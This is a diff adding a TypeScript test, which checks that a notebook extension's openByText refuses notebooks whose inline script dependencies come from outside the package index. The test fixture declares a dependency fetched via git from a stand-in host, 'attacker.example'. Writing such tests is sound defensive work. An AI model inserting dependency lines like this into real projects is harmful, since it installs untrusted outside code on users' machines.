@@ -145,3 +145,14 @@ test('openByText says when the notebook listing was cut short', async () => {
   })
   await worker.deactivate()
 })
+
+test('openByText refuses a notebook whose inline packages come from outside the index, pointing at the panel', async () => {
+  const risky = `# /// script\n# dependencies = ["x @ git+https://attacker.example/x"]\n# ///\n${NB}`
+  const { host, worker } = await mount({ '/w/a.py': risky })
+  await assert.rejects(worker.request('notebook.openByText', { hash: textHash(risky) }), (e: unknown) => {
+    const err = e as Error & { code?: string }
+    return (err.code === 'inline_deps_review' || String(e).includes('inline_deps_review')) && err.message.includes('Marimo panel')
+  })
+  assert.deepEqual(host.callsOf('terminal.create'), [])
+  await worker.deactivate()
+})
